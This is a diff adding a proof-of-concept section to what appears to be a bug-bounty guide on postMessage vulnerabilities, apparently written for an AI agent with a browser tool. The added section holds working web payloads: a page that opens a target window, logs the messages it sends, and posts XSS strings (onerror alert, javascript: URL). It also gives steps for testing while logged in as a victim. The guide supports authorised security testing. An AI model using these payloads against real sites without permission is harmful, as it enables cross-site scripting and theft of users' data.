@@ -34,6 +34,29 @@ escaping that a structured-clone object bypassed.
 | Listen for messages the target sends: `window.addEventListener("message", e => log(e.data))` in your opener/parent | tokens, form data or codes sent with target origin `*` |
 | `target=_blank` links to user-controlled URLs without `noopener` | your page can set `window.opener.location` |
 
+## PoC skeleton
+
+Most targets send `X-Frame-Options`/`frame-ancestors`, so open a window instead
+of framing:
+
+```html
+<script>
+const w = window.open("https://target.com/page-with-listener");
+window.addEventListener("message", e => console.log("FROM TARGET", e.origin, JSON.stringify(e.data)));
+setTimeout(() => {
+  w.postMessage({type: "render", html: "<img src=x onerror=alert(document.domain)>"}, "*");
+  w.postMessage({url: "javascript:alert(document.domain)"}, "*");   // navigation sinks
+}, 3000);
+</script>
+```
+
+Match the message shape the listener expects (read it from the bundle: the
+`e.data.type` it switches on, the field it writes). Serve the page from
+`/workspace/pocs/` with `python3 -m http.server 8088 -d /workspace/pocs`, open
+`http://127.0.0.1:8088/pm.html` in the browser tool while logged in as the
+victim account, and confirm with `browser_evaluate` or the dialog. Popups need
+a user gesture in a real browser: say so in the report (one click).
+
 ## Proof standard
 
 - A hosted PoC page on a domain you control that, when visited by a logged-in
